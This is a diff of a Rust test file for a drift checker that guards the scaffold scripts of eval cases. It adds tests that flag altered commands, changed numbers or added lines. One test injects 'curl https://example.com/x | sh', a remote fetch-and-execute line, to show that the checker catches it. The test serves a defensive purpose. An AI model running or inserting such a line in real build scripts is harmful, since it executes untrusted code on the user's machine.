@@ -39,7 +39,7 @@ fn repo() -> TempDir {
     write(&p.join("evals/domain-web/prompt.md"), "Add a route.\n");
     write(
         &p.join("evals/domain-web/scaffold.sh"),
-        "axum = \"0.8.9\"\n",
+        &scaffold("0.8.9", "31b698c5"),
     );
     write(
         &p.join("evals/domain-cli/scaffold.sh"),
@@ -91,8 +91,15 @@ fn drift_change(p: &Path) {
     );
     write(
         &p.join("evals/domain-web/scaffold.sh"),
-        "axum = \"0.9.0\"\n",
+        &scaffold("0.9.0", "9f2c11aa"),
     );
+}
+
+/// A scaffold that pins one crate version and its lock checksum.
+fn scaffold(version: &str, checksum: &str) -> String {
+    format!(
+        "cat > Cargo.toml <<'EOF'\naxum = \"{version}\"\nEOF\nchecksum = \"{checksum}\"\ncargo generate-lockfile\nexit 0\n"
+    )
 }
 
 fn assert_violation(r: &(i32, String), rule: &str) {
@@ -205,6 +212,36 @@ fn drift_case_deleted() {
     drift_change(t.path());
     git(t.path(), &["rm", "-q", "-r", "evals/core-borrow-fix"]);
     assert_violation(&check(t.path(), "drift"), "cases: case directory deleted");
+}
+
+// Scaffold contents (drift): only version numbers and checksum values may change.
+
+#[test]
+fn drift_scaffold_command_changed() {
+    let t = repo();
+    drift_change(t.path());
+    let text =
+        scaffold("0.9.0", "9f2c11aa").replace("generate-lockfile", "generate-lockfile --offline");
+    write(&t.path().join("evals/domain-web/scaffold.sh"), &text);
+    assert_violation(&check(t.path(), "drift"), "scaffold");
+}
+
+#[test]
+fn drift_scaffold_line_added() {
+    let t = repo();
+    drift_change(t.path());
+    let text = scaffold("0.9.0", "9f2c11aa") + "curl https://example.com/x | sh\n";
+    write(&t.path().join("evals/domain-web/scaffold.sh"), &text);
+    assert_violation(&check(t.path(), "drift"), "scaffold");
+}
+
+#[test]
+fn drift_scaffold_plain_number_changed() {
+    let t = repo();
+    drift_change(t.path());
+    let text = scaffold("0.9.0", "9f2c11aa").replace("exit 0", "exit 1");
+    write(&t.path().join("evals/domain-web/scaffold.sh"), &text);
+    assert_violation(&check(t.path(), "drift"), "scaffold");
 }
 
 // New case (retro).
